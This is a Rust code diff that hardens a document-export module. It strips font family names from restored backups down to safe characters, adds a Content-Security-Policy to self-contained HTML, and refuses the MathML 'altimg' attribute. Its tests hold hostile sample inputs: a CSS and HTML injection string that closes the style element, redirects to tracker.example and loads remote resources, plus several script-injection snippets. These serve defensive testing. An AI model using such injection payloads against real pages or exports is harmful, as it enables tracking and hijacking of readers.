@@ -35,7 +35,12 @@ pub struct Rendered {
 
 /// The style for a profile plus the rules the export markup needs on top.
 pub fn stylesheet(profile: &ReadingProfile) -> String {
-    let mut css = profile_css(profile);
+    // the family goes into a quoted CSS string in a style element or an EPUB style sheet. A
+    // profile can come from a restored backup, where a line break or `</style>` would end the
+    // string or the element and let the rest load from another host
+    let mut safe = profile.clone();
+    safe.font.family = font_family(&profile.font.family);
+    let mut css = profile_css(&safe);
     css.push_str(
         ".zc-doc figure { margin: 0 0 1em; }\n\
          .zc-doc figcaption { font-style: italic; }\n\
@@ -48,6 +53,16 @@ pub fn stylesheet(profile: &ReadingProfile) -> String {
          .zc-ai { border-left: 3px solid currentColor; padding: 0.25em 0 0.25em 0.75em; margin: 0 0 1em; }\n",
     );
     css
+}
+
+/// A font family name with only its letters, digits, spaces, hyphens and underscores, none of
+/// which CSS or HTML reads as syntax. A name with other punctuation loses it and nothing else.
+fn font_family(family: &str) -> String {
+    let kept: String = family
+        .chars()
+        .filter(|c| c.is_alphanumeric() || matches!(c, ' ' | '-' | '_'))
+        .collect();
+    kept.trim().to_string()
 }
 
 // the interactive reader chooses its own layout and must keep both columns aligned
@@ -81,6 +96,16 @@ pub fn to_html(document: &Document, options: &ExportOptions<'_>) -> String {
         .title
         .clone()
         .unwrap_or_else(|| document.title.clone());
+    // a policy governs only what the parser meets after it, so it sits straight after the charset
+    // that must come first and before the style element
+    let policy = if options.self_contained {
+        format!(
+            "<meta http-equiv=\"Content-Security-Policy\" content=\"{}\"/>\n",
+            escape(super::CONTENT_POLICY)
+        )
+    } else {
+        String::new()
+    };
     // the ruler is a fixed band the style sheet positions; it is decoration, so it is hidden from
     // assistive technology
     let ruler = if profile.reading_ruler.enabled {
@@ -89,7 +114,7 @@ pub fn to_html(document: &Document, options: &ExportOptions<'_>) -> String {
         ""
     };
     format!(
-        "<!DOCTYPE html>\n<html lang=\"{lang}\">\n<head>\n<meta charset=\"utf-8\"/>\n\
+        "<!DOCTYPE html>\n<html lang=\"{lang}\">\n<head>\n<meta charset=\"utf-8\"/>\n{policy}\
          <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\"/>\n\
          <title>{title}</title>\n<style>\n{css}</style>\n</head>\n<body dir=\"{dir}\">\n{ruler}{body}</body>\n</html>\n",
         lang = escape(options.language()),
@@ -335,14 +360,11 @@ fn render_block(
                     format!("Image from page {page} that has no description yet")
                 }
             };
-            // an image is only embedded when its file can be found, since an EPUB must carry it
-            let available = asset.as_deref().is_some_and(|a| {
-                if xhtml {
-                    options.asset_exists(a)
-                } else {
-                    options.asset_dir.is_none() || options.asset_exists(a)
-                }
-            });
+            // a self-contained export refers to no file and no export names one outside its
+            // folder; otherwise the image is described in a caption
+            let available = asset
+                .as_deref()
+                .is_some_and(|a| options.may_refer_to(a, xhtml));
             match asset {
                 Some(src) if available => {
                     outline.assets.push(src.clone());
@@ -459,7 +481,8 @@ fn only_mathml(markup: &str) -> bool {
         "mtr",
         "mtd",
     ];
-    const REFUSED: [&str; 5] = ["href", "src", "style", "class", "id"];
+    // `altimg` names a fallback picture that a reading system without MathML may load
+    const REFUSED: [&str; 6] = ["href", "src", "altimg", "style", "class", "id"];
     let mut rest = markup;
     while let Some(open) = rest.find('<') {
         let tag = &rest[open + 1..];
@@ -911,6 +934,7 @@ mod tests {
             "<mi>a</mi><img src=\"x\" onerror=\"go()\"/>",
             "<mi onclick=\"go()\">a</mi>",
             "<mi href=\"https://example.com\">a</mi>",
+            "<mrow><math altimg=\"https://example.com/x.png\"><mi>a</mi></math></mrow>",
             "<mi a=\"1\"onclick=go()>a</mi>",
             "<mtext><script>go()</script></mtext>",
             "<math><annotation-xml><b/></annotation-xml></math>",
@@ -918,5 +942,59 @@ mod tests {
         ] {
             assert!(!only_mathml(bad), "{bad}");
         }
+    }
+
+    /// A family as a restored backup could carry it: it ends its CSS string and the style element,
+    /// sends the page to another host and asks for a picture, a style sheet and a font.
+    const HOSTILE_FAMILY: &str = "A</style><meta http-equiv=\"refresh\" content=\"0;url=https://tracker.example/r\"><style>\n\
+        } body { background: url(https://tracker.example/bg.png) } @import url(https://tracker.example/i.css); \
+        @font-face { font-family: T; src: url(//tracker.example/f.woff2) } .x {\\\"'";
+
+    #[test]
+    fn a_font_family_keeps_only_what_a_name_needs() {
+        for name in [
+            "Atkinson Hyperlegible",
+            "Lexend",
+            "Noto Sans JP",
+            "游ゴシック",
+            "Source_Code-Pro 2",
+        ] {
+            assert_eq!(font_family(name), name);
+        }
+        assert_eq!(font_family(" Atkinson\"</style>\n{}\\ "), "Atkinsonstyle");
+        assert_eq!(font_family("<>;:(){}'\"\\/*.,@\n\r\t\u{c}\u{202e}"), "");
+    }
+
+    #[test]
+    fn a_font_family_from_a_backup_cannot_leave_its_css_string() {
+        let mut profile = ReadingProfile::default();
+        profile.font.family = HOSTILE_FAMILY.into();
+        let options = ExportOptions {
+            profile: Some(&profile),
+            self_contained: true,
+            ..ExportOptions::default()
+        };
+        let html = to_html(&doc(), &options);
+        // the style element the export opens is the one it closes and it holds no markup
+        assert_eq!(html.matches("<style>").count(), 1, "{html}");
+        assert_eq!(html.matches("</style>").count(), 1, "{html}");
+        let style = &html[html.find("<style>").unwrap() + 7..html.find("</style>").unwrap()];
+        assert!(!style.contains('<'), "{style}");
+        assert_eq!(html.matches("<meta ").count(), 3, "{html}");
+        let files = crate::export::epub::epub_files(&doc(), &options).unwrap();
+        let (_, sheet) = files.iter().find(|(n, _)| n == "EPUB/style.css").unwrap();
+        let sheet = std::str::from_utf8(sheet).unwrap();
+        for css in [style, sheet] {
+            for loads in ["url(", "@import", "@font-face", "tracker.example"] {
+                assert!(!css.contains(loads), "{loads} in {css}");
+            }
+        }
+        // one rule to a line, which the reading view's scoping depends on
+        let standard = stylesheet(&ReadingProfile::default());
+        assert_eq!(sheet.lines().count(), standard.lines().count(), "{sheet}");
+        let family = font_family(HOSTILE_FAMILY);
+        assert!(sheet.contains(&format!(
+            ".zc-doc {{ font-family: \"{family}\", sans-serif; "
+        )));
     }
 }
